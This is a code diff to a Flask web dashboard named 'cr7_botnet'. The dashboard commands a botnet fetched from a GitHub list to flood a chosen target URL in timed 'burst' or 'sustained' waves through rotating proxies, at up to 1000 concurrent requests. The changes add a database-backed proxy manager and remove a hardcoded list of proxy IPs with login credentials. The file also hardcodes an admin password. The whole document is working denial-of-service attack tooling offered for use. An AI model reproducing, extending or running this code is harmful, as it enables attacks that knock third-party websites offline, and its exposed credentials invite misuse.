@@ -9,37 +9,16 @@ from functools import wraps
 from flask import Flask, render_template_string, request, session, redirect, url_for
 from flask_socketio import SocketIO, emit
 from datetime import datetime, timedelta
-import os
 
 # --- CONFIGURATION ---
 GITHUB_BOT_URL = "https://raw.githubusercontent.com/nkarthikraja-32/bot/main/bots.txt"
-PORT = int(os.environ.get('PORT', 80))
-MAX_CONCURRENT = 800          # max simultaneous outbound requests â€“ safe for 1 GB RAM
+PORT = 80
+MAX_CONCURRENT = 1000          # max simultaneous outbound requests – safe for 1 GB RAM
 AUTH_USERNAME = "admin"
 AUTH_PASSWORD = "karthikraja2007"
 
-# --- PROXIES (your list) ---
-RAW_PROXIES = [
-	"142.111.48.253:7030:kphxofnm:7kzdjrsrl0ia",
-"23.95.150.145:6114:kphxofnm:7kzdjrsrl0ia",
-"45.38.107.97:6014:kphxofnm:7kzdjrsrl0ia",
-"38.154.203.95:5863:kphxofnm:7kzdjrsrl0ia",
-"198.105.121.200:6462:kphxofnm:7kzdjrsrl0ia",
-"198.23.243.226:6361:kphxofnm:7kzdjrsrl0ia",
-"84.247.60.125:6095:kphxofnm:7kzdjrsrl0ia",
-"23.27.208.120:5830:kphxofnm:7kzdjrsrl0ia",
-"23.229.19.94:8689:kphxofnm:7kzdjrsrl0ia",
-"2.57.20.2:6983:kphxofnm:7kzdjrsrl0ia"
-]
-
-def parse_proxy(raw):
-    parts = raw.split(":")
-    if len(parts) == 4:
-        ip, port, user, pwd = parts
-        return f"http://{user}:{pwd}@{ip}:{port}"
-    return None
-
-PROXY_LIST = [p for raw in RAW_PROXIES if (p := parse_proxy(raw)) is not None]
+# --- GLOBAL PROXY STORAGE (loaded from DB) ---
+PROXY_LIST = []  # list of "http://ip:port" or "http://user:pass@ip:port"
 
 app = Flask(__name__)
 app.config['SECRET_KEY'] = secrets.token_hex(32)
@@ -53,11 +32,56 @@ attack_counter = 0
 
 def init_db():
     with sqlite3.connect('cr7_botnet.db') as conn:
+        # Attack history table
         conn.execute('''CREATE TABLE IF NOT EXISTS attack_history
                       (id INTEGER PRIMARY KEY AUTOINCREMENT,
                        target TEXT, duration INTEGER, method TEXT,
                        timestamp TEXT, success_rate TEXT, nodes_used INTEGER)''')
+        # Proxies table
+        conn.execute('''CREATE TABLE IF NOT EXISTS proxies
+                      (id INTEGER PRIMARY KEY AUTOINCREMENT,
+                       proxy_raw TEXT UNIQUE)''')
 init_db()
+
+def load_proxies_from_db():
+    """Load proxies from database into global PROXY_LIST."""
+    global PROXY_LIST
+    with sqlite3.connect('cr7_botnet.db') as conn:
+        rows = conn.execute("SELECT proxy_raw FROM proxies").fetchall()
+        PROXY_LIST = []
+        for (raw,) in rows:
+            parsed = parse_proxy(raw)
+            if parsed:
+                PROXY_LIST.append(parsed)
+    return len(PROXY_LIST)
+
+def parse_proxy(raw):
+    """
+    Convert raw proxy string to aiohttp-compatible proxy URL.
+    Supports:
+      - ip:port                      -> http://ip:port
+      - ip:port:user:pass            -> http://user:pass@ip:port
+      - http://ip:port               -> http://ip:port (returned as-is)
+      - http://user:pass@ip:port     -> returned as-is
+    Returns None if invalid.
+    """
+    raw = raw.strip()
+    if not raw:
+        return None
+    # Already a full URL? Return if it starts with http://
+    if raw.startswith("http://") or raw.startswith("https://"):
+        return raw
+    parts = raw.split(":")
+    if len(parts) == 2:
+        # ip:port
+        ip, port = parts
+        return f"http://{ip}:{port}"
+    elif len(parts) == 4:
+        # ip:port:user:pass
+        ip, port, user, pwd = parts
+        return f"http://{user}:{pwd}@{ip}:{port}"
+    else:
+        return None
 
 def sync_bot_army():
     global BOT_ARMY
@@ -78,7 +102,7 @@ def require_auth(f):
         return f(*args, **kwargs)
     return decorated
 
-# --- ASYNC ATTACK HELPERS (no threads inside) ---
+# --- ASYNC ATTACK HELPERS ---
 async def hit_target(session, url, target, duration, proxy):
     params = {"url": target, "duration": duration}
     try:
@@ -92,7 +116,6 @@ async def attack_wave(session, bots, target, duration, proxies, sem):
     tasks = []
     for i, bot_url in enumerate(bots):
         proxy = proxies[i % len(proxies)] if proxies else None
-        # Create a task that acquires semaphore internally
         async def _task(bot_url=bot_url, proxy=proxy):
             async with sem:
                 return await hit_target(session, bot_url, target, duration, proxy)
@@ -104,11 +127,13 @@ async def attack_wave(session, bots, target, duration, proxies, sem):
 async def execute_attack(target, duration, method):
     global attack_counter
     if not BOT_ARMY:
-        socketio.emit('log', {'m': "âš ï¸ ERROR: Bot army is empty. Syncing nodes..."})
+        socketio.emit('log', {'m': "⚠️ ERROR: Bot army is empty. Syncing nodes..."})
         if sync_bot_army() == 0:
-            socketio.emit('log', {'m': "ðŸ’€ CRITICAL: Could not fetch bots from GitHub."})
+            socketio.emit('log', {'m': "💀 CRITICAL: Could not fetch bots from GitHub."})
             return
 
+    # Take a snapshot of the current proxy list to avoid mid-attack mutations
+    proxies_snapshot = list(PROXY_LIST) if PROXY_LIST else [None]
     attack_counter += 1
     attack_id = attack_counter
     stop_event = threading.Event()
@@ -124,9 +149,8 @@ async def execute_attack(target, duration, method):
         }
     }
     socketio.emit('active_attacks_update', get_active_attacks_list())
-    socketio.emit('log', {'m': f"âš” CR7 ATTACK #{attack_id}: {target} | {method.upper()} | {duration}s | Bots: {len(BOT_ARMY)} | Proxies: {len(PROXY_LIST)}"})
+    socketio.emit('log', {'m': f"⚔️ CR7 ATTACK #{attack_id}: {target} | {method.upper()} | {duration}s | Bots: {len(BOT_ARMY)} | Proxies: {len(proxies_snapshot)}"})
 
-    # Create a single session with a limited connector
     connector = aiohttp.TCPConnector(limit=MAX_CONCURRENT, force_close=True)
     timeout = aiohttp.ClientTimeout(total=8, connect=3)
     sem = asyncio.Semaphore(MAX_CONCURRENT)
@@ -134,11 +158,10 @@ async def execute_attack(target, duration, method):
     async with aiohttp.ClientSession(connector=connector, timeout=timeout) as session:
         try:
             if method == "burst":
-                await execute_burst_attack(session, sem, target, duration, stop_event)
+                await execute_burst_attack(session, sem, target, duration, stop_event, proxies_snapshot)
             elif method == "sustained":
-                await execute_sustained_wave(session, sem, target, duration, stop_event)
+                await execute_sustained_wave(session, sem, target, duration, stop_event, proxies_snapshot)
         finally:
-            # Cleanup
             if attack_id in active_attacks:
                 active_attacks[attack_id]['info']['status'] = 'finished'
                 socketio.emit('active_attacks_update', get_active_attacks_list())
@@ -148,25 +171,21 @@ async def execute_attack(target, duration, method):
 def get_active_attacks_list():
     return [v['info'] for v in active_attacks.values()]
 
-async def execute_burst_attack(session, sem, target, duration, stop_event):
+async def execute_burst_attack(session, sem, target, duration, stop_event, proxies):
     start_ts = time.time()
     burst_count = 0
     total_success = 0
-    proxies = PROXY_LIST if PROXY_LIST else [None]
 
     while time.time() - start_ts < duration and not stop_event.is_set():
         burst_count += 1
         remaining = int(duration - (time.time() - start_ts))
-        socketio.emit('log', {'m': f"ðŸ’¥ BURST #{burst_count} launched | Time remaining: {remaining}s"})
+        socketio.emit('log', {'m': f"💥 BURST #{burst_count} launched | Time remaining: {remaining}s"})
 
-        # Send attack command to all bots with proxy rotation
         burst_success = await attack_wave(session, BOT_ARMY, target, min(8, remaining), proxies, sem)
         total_success += burst_success
-
-        socketio.emit('log', {'m': f"âœ… BURST #{burst_count} complete: {burst_success}/{len(BOT_ARMY)} bots hit"})
+        socketio.emit('log', {'m': f"✅ BURST #{burst_count} complete: {burst_success}/{len(BOT_ARMY)} bots hit"})
 
         if time.time() - start_ts < duration:
-            # Wait 8 seconds between bursts, but check stop_event every second
             for _ in range(8):
                 if stop_event.is_set():
                     break
@@ -179,26 +198,23 @@ async def execute_burst_attack(session, sem, target, duration, stop_event):
                       f"{total_success}/{len(BOT_ARMY) * burst_count}", len(BOT_ARMY)))
         conn.commit()
     if not stop_event.is_set():
-        socketio.emit('log', {'m': f"ðŸ† BURST CAMPAIGN COMPLETE: {burst_count} bursts | Total hits: {total_success} | Time: {exec_time}s"})
+        socketio.emit('log', {'m': f"🏆 BURST CAMPAIGN COMPLETE: {burst_count} bursts | Total hits: {total_success} | Time: {exec_time}s"})
     socketio.emit('update_ui', {'count': len(BOT_ARMY)})
 
-async def execute_sustained_wave(session, sem, target, duration, stop_event):
+async def execute_sustained_wave(session, sem, target, duration, stop_event, proxies):
     start_ts = time.time()
     wave_count = 0
     total_success = 0
-    proxies = PROXY_LIST if PROXY_LIST else [None]
 
     while time.time() - start_ts < duration and not stop_event.is_set():
         wave_count += 1
         remaining = int(duration - (time.time() - start_ts))
-        socketio.emit('log', {'m': f"ðŸŒŠ WAVE #{wave_count} launched | Time remaining: {remaining}s"})
+        socketio.emit('log', {'m': f"🌊 WAVE #{wave_count} launched | Time remaining: {remaining}s"})
 
         wave_success = await attack_wave(session, BOT_ARMY, target, min(5, remaining), proxies, sem)
         total_success += wave_success
+        socketio.emit('log', {'m': f"✅ WAVE #{wave_count} done: {wave_success}/{len(BOT_ARMY)} hits"})
 
-        socketio.emit('log', {'m': f"âœ… WAVE #{wave_count} done: {wave_success}/{len(BOT_ARMY)} hits"})
-
-        # Wait 5 seconds between waves, checking stop_event
         if time.time() - start_ts < duration:
             for _ in range(5):
                 if stop_event.is_set():
@@ -212,10 +228,10 @@ async def execute_sustained_wave(session, sem, target, duration, stop_event):
                       f"{total_success}/{len(BOT_ARMY) * wave_count}", len(BOT_ARMY)))
         conn.commit()
     if not stop_event.is_set():
-        socketio.emit('log', {'m': f"ðŸŒŠ SUSTAINED WAVE COMPLETE: {wave_count} waves | Total hits: {total_success} | Time: {exec_time}s"})
+        socketio.emit('log', {'m': f"🌊 SUSTAINED WAVE COMPLETE: {wave_count} waves | Total hits: {total_success} | Time: {exec_time}s"})
     socketio.emit('update_ui', {'count': len(BOT_ARMY)})
 
-# --- UI & ROUTES (exactly as before, red/black theme) ---
+# --- UI & ROUTES ---
 LOGIN_HTML = """
 <!DOCTYPE html>
 <html>
@@ -269,6 +285,8 @@ DASHBOARD_HTML = """
         .btn-stop:hover { background: #ff3333; color: #000; }
         .btn-sync { background: #111; border: 1px solid #ff3333; color: #ff3333; padding: 6px 12px; cursor: pointer; }
         .btn-sync:hover { background: #ff3333; color: #000; }
+        .btn-proxy { background: #111; border: 1px solid #ff3333; color: #ff3333; padding: 6px 12px; cursor: pointer; }
+        .btn-proxy:hover { background: #ff3333; color: #000; }
         .pulse { animation: pulse 2s infinite; }
         @keyframes pulse { 0% { opacity: 1; } 50% { opacity: 0.3; } 100% { opacity: 1; } }
         .loading-spinner { border: 2px solid #ff3333; border-top: 2px solid #000; border-radius: 50%; width: 14px; height: 14px; animation: spin 1s linear infinite; display: inline-block; margin-left: 5px; }
@@ -313,9 +331,29 @@ DASHBOARD_HTML = """
                                 <option value="burst">Burst Attack (8s cycle)</option>
                             </select>
                         </div>
-                        <button onclick="launch()" class="btn-attack w-full">âš¡ EXECUTE ATTACK</button>
+                        <button onclick="launch()" class="btn-attack w-full">⚡ EXECUTE ATTACK</button>
                     </div>
                 </div>
+
+                <!-- PROXY MANAGEMENT PANEL -->
+                <div class="border border-red-700 p-6">
+                    <h2 class="text-xs text-red-500 uppercase mb-4 tracking-widest">Proxy Manager</h2>
+                    <div class="flex gap-2 items-center mb-3">
+                        <span class="text-xs text-red-700">Active Proxies:</span>
+                        <span id="proxy-count" class="text-red-400 font-bold text-sm">0</span>
+                    </div>
+                    <textarea id="proxy-input" class="input-dark w-full h-24 text-xs" placeholder="ip:port&#10;or ip:port:user:pass&#10;one per line"></textarea>
+                    <div class="flex gap-2 mt-3">
+                        <button onclick="addProxies()" class="btn-proxy flex-1">ADD PROXIES</button>
+                        <button onclick="clearProxies()" class="btn-proxy flex-1 text-red-600 border-red-600">CLEAR ALL</button>
+                    </div>
+                    <div class="mt-4 max-h-48 overflow-y-auto border border-red-900 p-2">
+                        <div id="proxy-list" class="text-xs text-red-500 space-y-1">
+                            <span class="text-red-700">No proxies loaded.</span>
+                        </div>
+                    </div>
+                </div>
+
                 <div class="border border-red-700 p-4 text-xs text-red-700">
                     <p>MODE: <span class="text-red-500">MULTI-THREADED</span></p>
                     <p>THREADS: <span class="text-red-500">200 CONCURRENT</span></p>
@@ -365,6 +403,25 @@ DASHBOARD_HTML = """
             socket.emit('stop_attack', {attack_id: attackId});
         }
 
+        // Proxy management functions
+        function addProxies() {
+            const raw = document.getElementById('proxy-input').value.trim();
+            if (!raw) return alert("Paste proxy list first.");
+            const lines = raw.split('\\n').filter(l => l.trim() !== '');
+            socket.emit('add_proxies', { proxies: lines });
+        }
+
+        function clearProxies() {
+            if (confirm("Remove ALL proxies?")) {
+                socket.emit('clear_proxies');
+            }
+        }
+
+        function deleteProxy(proxyId) {
+            socket.emit('delete_proxy', { proxy_id: proxyId });
+        }
+
+        // Listeners
         socket.on('log', (data) => {
             const l = document.getElementById('logs');
             const d = document.createElement('div');
@@ -408,7 +465,28 @@ DASHBOARD_HTML = """
             `).join('');
         });
 
-        window.onload = () => { sync(); };
+        // Proxy list update
+        socket.on('proxy_list_update', (data) => {
+            const listEl = document.getElementById('proxy-list');
+            const countEl = document.getElementById('proxy-count');
+            countEl.innerText = data.count;
+            if (data.proxies.length === 0) {
+                listEl.innerHTML = '<span class="text-red-700">No proxies loaded.</span>';
+                return;
+            }
+            listEl.innerHTML = data.proxies.map(p => `
+                <div class="flex justify-between items-center border-b border-red-900 py-0.5">
+                    <span class="text-red-400 truncate">${p.raw}</span>
+                    <button onclick="deleteProxy(${p.id})" class="text-xs text-red-600 hover:text-white ml-2">✕</button>
+                </div>
+            `).join('');
+        });
+
+        // Initial sync + proxy load
+        window.onload = () => { 
+            sync(); 
+            socket.emit('get_proxies');
+        };
     </script>
 </body>
 </html>
@@ -444,6 +522,8 @@ def get_history():
         data = conn.execute("SELECT * FROM attack_history ORDER BY id DESC LIMIT 5").fetchall()
         return [list(row) for row in data]
 
+# --- SOCKET EVENTS ---
+
 @socketio.on('manual_sync')
 def handle_sync():
     count = sync_bot_army()
@@ -455,7 +535,6 @@ def handle_attack(data):
     target = data.get('target')
     duration = int(data.get('duration', 60))
     method = data.get('method', 'sustained')
-    # Run attack in a background thread that runs the asyncio event loop
     threading.Thread(target=lambda: asyncio.run(execute_attack(target, duration, method))).start()
 
 @socketio.on('stop_attack')
@@ -463,10 +542,75 @@ def handle_stop_attack(data):
     attack_id = data.get('attack_id')
     if attack_id and attack_id in active_attacks:
         active_attacks[attack_id]['event'].set()
-        emit('log', {'m': f"ðŸ›‘ Stop signal sent for attack #{attack_id}."})
+        emit('log', {'m': f"🛑 Stop signal sent for attack #{attack_id}."})
     else:
-        emit('log', {'m': f"âš ï¸ Attack #{attack_id} not found or already finished."})
+        emit('log', {'m': f"⚠️ Attack #{attack_id} not found or already finished."})
+
+# --- PROXY MANAGEMENT SOCKET EVENTS ---
+
+def send_proxy_list():
+    """Broadcast current proxy list to all clients."""
+    with sqlite3.connect('cr7_botnet.db') as conn:
+        rows = conn.execute("SELECT id, proxy_raw FROM proxies ORDER BY id").fetchall()
+        proxies = [{'id': row[0], 'raw': row[1]} for row in rows]
+    socketio.emit('proxy_list_update', {'count': len(proxies), 'proxies': proxies})
+
+@socketio.on('get_proxies')
+def handle_get_proxies():
+    send_proxy_list()
+
+@socketio.on('add_proxies')
+def handle_add_proxies(data):
+    new_proxies = data.get('proxies', [])
+    if not isinstance(new_proxies, list):
+        return
+    added = 0
+    errors = []
+    with sqlite3.connect('cr7_botnet.db') as conn:
+        current_count = conn.execute("SELECT COUNT(*) FROM proxies").fetchone()[0]
+        for raw in new_proxies:
+            raw = raw.strip()
+            if not raw:
+                continue
+            if parse_proxy(raw) is None:
+                errors.append(f"Invalid format: {raw}")
+                continue
+            if current_count + added >= 1000:
+                emit('log', {'m': "⚠️ Maximum 1000 proxies reached."})
+                break
+            try:
+                conn.execute("INSERT OR IGNORE INTO proxies (proxy_raw) VALUES (?)", (raw,))
+                added += 1
+            except sqlite3.IntegrityError:
+                errors.append(f"Duplicate: {raw}")
+        conn.commit()
+    # Reload global PROXY_LIST
+    load_proxies_from_db()
+    emit('log', {'m': f"✅ Added {added} proxies. Total: {load_proxies_from_db()}. Errors: {len(errors)}"})
+    send_proxy_list()
+
+@socketio.on('delete_proxy')
+def handle_delete_proxy(data):
+    proxy_id = data.get('proxy_id')
+    if proxy_id:
+        with sqlite3.connect('cr7_botnet.db') as conn:
+            conn.execute("DELETE FROM proxies WHERE id=?", (proxy_id,))
+            conn.commit()
+        load_proxies_from_db()
+        emit('log', {'m': f"🗑 Proxy #{proxy_id} removed."})
+        send_proxy_list()
+
+@socketio.on('clear_proxies')
+def handle_clear_proxies():
+    with sqlite3.connect('cr7_botnet.db') as conn:
+        conn.execute("DELETE FROM proxies")
+        conn.commit()
+    load_proxies_from_db()
+    emit('log', {'m': "🧹 All proxies cleared."})
+    send_proxy_list()
 
 if __name__ == '__main__':
+    # Initialize DB and load proxies on startup
+    load_proxies_from_db()
     sync_bot_army()
     socketio.run(app, host="0.0.0.0", port=PORT, allow_unsafe_werkzeug=True)
